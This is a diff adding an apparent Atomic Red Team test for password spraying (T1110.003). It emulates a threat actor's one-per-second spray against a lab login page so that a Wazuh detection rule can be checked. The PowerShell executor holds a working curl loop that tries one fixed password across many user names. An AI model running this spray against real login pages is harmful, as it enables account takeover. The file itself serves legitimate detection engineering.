@@ -1,0 +1,49 @@
+attack_technique: T1110.003
+display_name: 'Brute Force: Password Spraying'
+atomic_tests:
+- name: ARTEX - Web login password spray at a fixed rhythm
+  auto_generated_guid: 5d706d4c-769f-4b84-a84b-11813b664b3e
+  description: |
+    Emulates the ARTEX password spray pattern: one password tried against many
+    users, one attempt per second (median interval of 1 second reported by Wiz
+    via ThreatDefence), with a single user agent for the burst. Requests are
+    POSTs to a login path on the lab web server; no real account is targeted.
+    Expected Wazuh telemetry: Apache POST lines to the login path from one
+    source; ARTEX web spray rule (frequency over POST to login paths).
+  supported_platforms:
+  - windows
+  - linux
+  input_arguments:
+    target_url:
+      description: Base URL of the lab web server (no trailing slash)
+      type: string
+      default: http://192.0.2.10
+    login_path:
+      description: Login path that receives the POSTs
+      type: string
+      default: /login.php
+    user_agent:
+      description: User agent sent with every request
+      type: string
+      default: ReconProbe/1.0
+    user_count:
+      description: Number of distinct user names sprayed
+      type: integer
+      default: 30
+    delay_ms:
+      description: Pause between attempts in milliseconds (1000 = 1 per second)
+      type: integer
+      default: 1000
+  executor:
+    name: powershell
+    elevation_required: false
+    command: |
+      $c = if ($IsLinux -or $IsMacOS) { 'curl' } else { 'curl.exe' }
+      $out = [System.IO.Path]::GetTempPath() + 'artex-lab.out'
+      for ($i = 1; $i -le #{user_count}; $i++) {
+        $u = 'artexlab.user' + $i
+        & $c -s -o $out -w "%{http_code} $u`n" -A "#{user_agent}" -X POST --data "username=$u&password=Spring2026!" "#{target_url}#{login_path}"
+        Start-Sleep -Milliseconds #{delay_ms}
+      }
+    cleanup_command: |
+      Remove-Item ([System.IO.Path]::GetTempPath() + 'artex-lab.out') -ErrorAction Ignore
